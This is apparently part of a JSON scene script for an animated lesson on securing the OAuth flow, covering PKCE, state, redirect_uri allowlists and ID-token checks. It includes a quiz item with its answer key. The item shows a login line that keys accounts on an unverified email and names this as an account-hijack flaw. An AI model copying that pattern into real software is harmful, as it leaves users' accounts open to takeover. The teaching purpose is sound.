+   "zone": "L/R SPLIT",
+   "name": "Locking down The OAuth Dance end to end",
+   "metaphor": "A lock-up bench: shield padlocks snap onto each handoff joint above, while the transport fixes and the identity fixes are laid out as two tool trays below.",
+   "visual_identity": "lock-up bench / shield padlocks / two tool trays",
+   "elements": [
+    {
+     "id": "locks",
+     "type": "MetaphorScene",
+     "slot": "full",
+     "data": {
+      "layout": "lockbench",
+      "actors": [
+       {
+        "id": "j1",
+        "kind": "lock",
+        "x": -560,
+        "y": -175,
+        "w": 430,
+        "h": 86,
+        "label": "Client app -> OAuth provider",
+        "sub": "redirect_uri",
+        "tone": "coral"
+       },
+       {
+        "id": "j2",
+        "kind": "lock",
+        "x": -20,
+        "y": -175,
+        "w": 430,
+        "h": 86,
+        "label": "Consent -> Token",
+        "tone": "coral"
+       },
+       {
+        "id": "j3",
+        "kind": "lock",
+        "x": 520,
+        "y": -175,
+        "w": 430,
+        "h": 86,
+        "label": "Client uses token",
+        "sub": "audience",
+        "tone": "coral"
+       },
+       {
+        "id": "transport",
+        "kind": "card",
+        "x": -420,
+        "y": 70,
+        "w": 760,
+        "h": 210,
+        "title": "Transport",
+        "lines": [
+         "1. Authorization Code + PKCE (S256)",
+         "implicit flow disabled",
+         "2. Session-bound cryptographic state",
+         "3. Exact byte-for-byte redirect_uri allowlist",
+         "Referrer-Policy: no-referrer"
+        ],
+        "tone": "mint"
+       },
+       {
+        "id": "identity",
+        "kind": "card",
+        "x": 430,
+        "y": 70,
+        "w": 700,
+        "h": 210,
+        "title": "Identity",
+        "lines": [
+         "OpenID Connect signed ID Token",
+         "verify(idToken, jwks, { issuer: EXPECTED_ISS, audience: CLIENT_ID })",
+         "(iss, sub)",
+         "email_verified === true",
+         "outbound URL allowlists on /reg"
+        ],
+        "tone": "mint"
+       },
+       {
+        "id": "dns",
+        "kind": "tag",
+        "x": 430,
+        "y": 210,
+        "w": 500,
+        "h": 44,
+        "label": "retired DNS records removed",
+        "tone": "muted"
+       }
+      ],
+      "links": [
+       {
+        "from": "j1",
+        "to": "j2",
+        "tone": "muted",
+        "dashed": true
+       },
+       {
+        "from": "j2",
+        "to": "j3",
+        "tone": "muted",
+        "dashed": true
+       }
+      ]
+     },
+     "focus": [
+      {
+       "t": "actor.j1",
+       "when": "client app oauth provider handoff redirect lock",
+       "act": "snap"
+      },
+      {
+       "t": "actor.j2",
+       "when": "consent token handoff referer lock",
+       "act": "snap"
+      },
+      {
+       "t": "actor.j3",
+       "when": "token client uses handoff audience lock",
+       "act": "snap"
+      },
+      {
+       "t": "actor.transport",
+       "when": "code pkce implicit state redirect allowlist referrer policy",
+       "act": "slide"
+      },
+      {
+       "t": "actor.identity",
+       "when": "openid connect id token issuer audience iss sub email verified",
+       "act": "slide"
+      },
+      {
+       "t": "actor.dns",
+       "when": "dns hygiene retired records no wildcards",
+       "act": "stamp"
+      }
+     ]
+    }
+   ]
+  },
+  {
+   "part": 5,
+   "zone": "QUIZ CARD",
+   "name": "Quiz 2: Auditing a patched Code + PKCE login",
+   "metaphor": "A full-frame quiz card; every transport lock is closed, yet the account key is still cut from an unverified email instead of the immutable issuer+subject pair.",
+   "visual_identity": "quiz board (patched login question)",
+   "elements": [
+    {
+     "id": "quiz",
+     "type": "QuizCard",
+     "slot": "full",
+     "data": {
+      "question": "A team migrates to Authorization Code + PKCE, enforces exact redirect_uri matching, validates session-bound state, and verifies both iss and aud on the OpenID Connect ID token. On sign-in, the backend runs: user = db.findByEmail(idToken.email) || db.create(idToken.email) with a multi-tenant provider where contact email is editable and unverified. Is login now safe?",
+      "options": [
+       "1) Yes, PKCE, state, exact redirect_uri, iss, and aud close every OAuth flaw",
+       "2) No, keying accounts on an unverified email instead of (iss, sub) still lets an attacker claim a victim's email in their own tenant and hijack the account",
+       "3) Yes, signed JWTs automatically guarantee email ownership"
+      ],
+      "answer": 1
+     },
+     "focus": [
+      {
+       "t": "question",
+       "when": "pkce redirect uri state iss aud idtoken email multi-tenant unverified",
+       "act": "hold"
+      },
+      {
+       "t": "option.0",
+       "when": "yes pkce state exact audience close flaws",
+       "act": "reveal"
+      },
+      {
+       "t": "option.1",
+       "when": "no unverified email iss sub tenant hijack account",
+       "act": "answer"
+      },
+      {
+       "t": "option.2",
+       "when": "signed jwts guarantee email ownership",
+       "act": "reveal"
+      }
+     ]
+    }
+   ]
+  },
+  {
+   "part": 6,
+   "zone": "FULL",
+   "name": "Recap: locking every step of The OAuth Dance",
+   "metaphor": "The completed Dance returns once, every flaw cleared and every transition shielded; four summary plates anchor beneath it.",
+   "visual_identity": "cleared Dance / four summary plates",
+   "elements": [
+    {
+     "id": "dance",
+     "type": "DanceBand",
+     "slot": "topband",
+     "data": {
+      "title": "The OAuth Dance",
+      "nodes": [
+       "User",
+       "Client app",
+       "OAuth provider",
+       "Consent",
+       "Token",
+       "Client uses token"
+      ],
+      "flaws": [],
+      "ordered": true
+     },
+     "focus": [
+      {
+       "t": "node.0",
+       "when": "user",
+       "act": "pulse"
+      },
+      {
+       "t": "node.1",
+       "when": "client app",
+       "act": "pulse"
+      },
+      {
+       "t": "node.2",
+       "when": "oauth provider",
+       "act": "pulse"
+      },
+      {
+       "t": "node.3",
+       "when": "consent",
+       "act": "pulse"
+      },
+      {
+       "t": "node.4",
+       "when": "token",
+       "act": "pulse"
+      },
+      {
+       "t": "node.5",
+       "when": "client uses token",
+       "act": "pulse"
+      }
+     ]
+    },
+    {
+     "id": "callouts",
+     "type": "Checklist",
+     "slot": "bottomrow",
+     "data": {
+      "title": "The OAuth Dance",
+      "ordered": true,
+      "rows": [
+       {
+        "text": "1. OAuth delegates permission (valet key); use OIDC for identity",
+        "state": "done"
+       },
+       {
+        "text": "2. Enforce Code + PKCE, session-bound state & no-referrer",
+        "state": "done"
+       },
+       {
+        "text": "3. Match redirect_uri byte-for-byte; eliminate open redirects & dangling DNS",
+        "state": "done"
+       },
+       {
+        "text": "4. Verify iss + aud, key on (iss, sub), and never auto-merge unverified emails",
+        "state": "done"
+       }
+      ]
+     },
+     "focus": [
+      {
+       "t": "row.0",
+       "when": "oauth permission valet key oidc identity",
+       "act": "check"
+      },
+      {
+       "t": "row.1",
+       "when": "code pkce state no-referrer enforce",
+       "act": "check"
+      },
+      {
+       "t": "row.2",
+       "when": "redirect uri byte-for-byte open redirects dangling dns",
+       "act": "check"
+      },
+      {
+       "t": "row.3",
+       "when": "iss aud iss sub unverified emails",
+       "act": "check"
+      }
+     ]
+    }
+   ]
+  }
+ ]
+}
